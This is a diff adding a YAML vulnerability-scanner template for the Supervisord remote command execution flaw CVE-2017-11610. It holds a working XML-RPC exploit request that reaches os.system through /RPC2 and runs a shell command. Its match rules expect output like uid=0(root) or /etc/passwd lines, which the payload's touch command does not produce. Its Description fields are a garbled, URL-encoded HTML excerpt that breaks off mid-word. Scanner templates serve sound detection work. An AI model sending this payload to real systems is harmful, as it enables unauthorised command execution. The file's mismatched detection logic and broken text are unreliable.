@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-6289'
+Name: 'Supervisord 远程命令执行漏洞复现（CVE-2017-11610）'
+CVEId: 'CVE-2017-11610'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/RPC2'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      <?xml version="1.0"?>
+      <methodCall>
+      <methodName>supervisor.supervisord.options.warnings.linecache.os.system</methodName>
+      <params>
+      <param>
+      <string>touch /tmp/success</string>
+      </param>
+      </params>
+      </methodCall>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Supervisord 远程命令执行漏洞复现（CVE-2017-11610）
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/CUEQPgFS1Z9qvc00I8vE8w"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685044883097.jpg" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685045616190.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685045616190.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E写在前面%3C/p%3E
+  %3Cp%3E因为工作中遇到了这个洞，简单了解后发现正好是 py 的源码，因此想依据前辈的分析做一下简单的代码分析，找到漏洞点。网上已经有很多类似的文章，这里只是自己做一下学习和复现，如有问题可以私信或评论。本人会第一时间解决。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685045616190.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685045616190.png" alt="image"%3E%3C/p%3E
+  %3Cp%3ESupervisord 简介%3C/p%3E
+  %3Cp%3ESupervisor 是一个用 Python 写的进程管理工具，可以很方便的用来在 UNIX-like 系统（不支持 Windows）下启动、重启（自动重启程序）、关闭进程（不仅仅是 Python 进程）%3C/p%3E
+  %3Cp%3ESupervisor 是一个 C/S 模型的程序，supervisord 是 server 端，supervisorctl 是 client 端，简单理解就是 client 输入 supervisor 的指令调用 server 端的 API 从而完成一些工作，如进程的管理。%3C/p%3E
+  %3Cp%3E而 Supervisor 的 Web 的服务其实很多人会用的比较多，也就是 sup
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12406）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112406
+  https://mp.weixin.qq.com/s/CUEQPgFS1Z9qvc00I8vE8w
+  https://pypi.org/project/supervisor/3.3.2/#files%3C/p%3E
+  https://vulhub.org/#/environments/supervisor/CVE-2017-11610/
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Supervisord 远程命令执行漏洞复现（CVE-2017-11610）
+    Description: |
+      【语料描述】Supervisord 远程命令执行漏洞复现（CVE-2017-11610）
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/CUEQPgFS1Z9qvc00I8vE8w"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685044883097.jpg" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685045616190.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685045616190.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E写在前面%3C/p%3E
+      %3Cp%3E因为工作中遇到了这个洞，简单了解后发现正好是 py 的源码，因此想依据前辈的分析做一下简单的代码分析，找到漏洞点。网上已经有很多类似的文章，这里只是自己做一下学习和复现，如有问题可以私信或评论。本人会第一时间解决。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685045616190.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719685045616190.png" alt="image"%3E%3C/p%3E
+      %3Cp%3ESupervisord 简介%3C/p%3E
+      %3Cp%3ESupervisor 是一个用 Python 写的进程管理工具，可以很方便的用来在 UNIX-like 系统（不支持 Windows）下启动、重启（自动重启程序）、关闭进程（不仅仅是 Python 进程）%3C/p%3E
+      %3Cp%3ESupervisor 是一个 C/S 模型的程序，supervisord 是 server 端，supervisorctl 是 client 端，简单理解就是 client 输入 supervisor 的指令调用 server 端的 API 从而完成一些工作，如进程的管理。%3C/p%3E
+      %3Cp%3E而 Supervisor 的 Web 的服务其实很多人会用的比较多，也就是 sup
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12406）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12406)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12406). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
